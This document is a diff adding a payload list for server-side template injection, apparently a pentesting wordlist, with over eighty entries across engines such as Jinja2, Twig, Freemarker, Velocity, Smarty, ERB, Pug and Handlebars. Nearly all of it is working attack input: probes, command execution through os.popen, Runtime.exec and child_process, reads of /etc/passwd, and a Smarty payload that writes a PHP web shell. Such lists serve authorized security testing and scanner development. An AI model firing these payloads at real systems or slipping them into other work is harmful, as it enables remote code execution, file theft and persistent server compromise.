@@ -1,0 +1,108 @@
+# SSTI (Server-Side Template Injection) Payloads - 80+
+# Covers: Jinja2, Twig, Freemarker, Velocity, Pebble, Smarty, Mako, Tornado, ERB, Slim, Jade/Pug
+# Detection / Probe payloads
+{{7*7}}
+${7*7}
+<%= 7*7 %>
+#{7*7}
+{7*7}
+{{7*'7'}}
+${7*'7'}
+*{7*7}
+@(7*7)
+{{foobar}}
+${foobar}
+<%= foobar %>
+#{foobar}
+{$foobar}
+# Jinja2 / Flask (Python)
+{{config}}
+{{config.items()}}
+{{self.__init__.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{''.class.mro()[1].subclasses()}}
+{{''.__class__.__mro__[2].__subclasses__()}}
+{{''.__class__.__mro__[1].__subclasses__()}}
+{{request.__class__}}
+{{request|attr('application')}}
+{{cycler.__init__.__globals__.os.popen('id').read()}}
+{{joiner.__init__.__globals__.os.popen('id').read()}}
+{{namespace.__init__.__globals__.os.popen('id').read()}}
+{% for x in ().__class__.__base__.__subclasses__() %}{% if "warning" in x.__name__ %}{{x()._module.__builtins__['__import__']('os').popen('id').read()}}{%endif%}{% endfor %}
+{{lipsum.__globals__["os"].popen('id').read()}}
+{{lipsum.__globals__.os.popen('id').read()}}
+{{range.__init__.__globals__.os.popen('id').read()}}
+# Twig (PHP)
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
+{{['id']|filter('system')}}
+{{['id']|filter('exec')}}
+{{['cat /etc/passwd']|filter('system')}}
+{{app.request.server.all|join(',')}}
+{{dump(app)}}
+{{_self.env.display("id")}}
+# Freemarker (Java)
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+${object.getClass().forName("java.lang.Runtime").getMethod("getRuntime").invoke(null).exec("id")}
+<#assign classloader=object.class.protectionDomain.classLoader>
+[#assign ex="freemarker.template.utility.Execute"?new()]${ex("id")}
+${object.class.forName("java.lang.Runtime").getRuntime().exec("id")}
+# Velocity (Java)
+#set($e="")
+#set($rt=$e.class.forName("java.lang.Runtime"))
+#set($chr=$e.class.forName("java.lang.Character"))
+#set($x=$rt.getRuntime().exec("id"))
+$class.inspect("java.lang.Runtime").type.getRuntime().exec("id").waitFor()
+# Pebble (Java)
+{% set cmd = 'id' %}
+{% set bytes = (1).TYPE.forName('java.lang.Runtime').methods[6].invoke(null,null).exec(cmd).inputStream.readAllBytes() %}
+{{ (1).TYPE.forName('java.lang.Runtime').methods[6].invoke(null,null).exec('id') }}
+# Smarty (PHP)
+{php}echo `id`;{/php}
+{system('id')}
+{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"<?php passthru($_GET['c']); ?>",self::clearConfig())}
+{if phpinfo()}{/if}
+{if system('id')}{/if}
+{self::getStreamVariable("file:///etc/passwd")}
+# Mako (Python)
+<%
+import os
+x=os.popen('id').read()
+%>
+${x}
+<% import os %>${os.popen("id").read()}
+${self.module.cache.util.os.popen("id").read()}
+# Tornado (Python)
+{% import os %}{{ os.popen("id").read() }}
+{% import subprocess %}{{ subprocess.check_output("id", shell=True) }}
+# ERB (Ruby)
+<%= system("id") %>
+<%= `id` %>
+<%= IO.popen('id').read %>
+<%= File.read('/etc/passwd') %>
+<%= Dir.entries('/') %>
+<%= require 'open3'; Open3.capture2('id')[0] %>
+# Slim (Ruby)
+= system('id')
+= `id`
+# Jade/Pug (Node.js)
+#{root.process.mainModule.require('child_process').execSync('id')}
+-var x = root.process
+-x = x.mainModule.require
+-x = x('child_process')
+= x.execSync('id')
+# Nunjucks (Node.js)
+{{range.constructor("return global.process.mainModule.require('child_process').execSync('id')")()}}
+# Handlebars (Node.js)
+{{#with "s" as |string|}}{{#with "e"}}{{#with split as |conslist|}}{{this.pop}}{{this.push (lookup string.sub "constructor")}}{{this.pop}}{{#with string.split as |codelist|}}{{this.pop}}{{this.push "return require('child_process').execSync('id');"}}{{this.pop}}{{#each conslist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}{{/with}}{{/with}}{{/with}}{{/with}}
+# Thymeleaf (Java)
+${T(java.lang.Runtime).getRuntime().exec('id')}
+[[${T(java.lang.Runtime).getRuntime().exec('id')}]]
+# Generic probe payloads
+{{4*4}}[[5*5]]
+${6*6}
+<%= 8*8 %>
+#{9*9}
+{{self}}
+{{dump()}}
+{{_self}}
+${true}
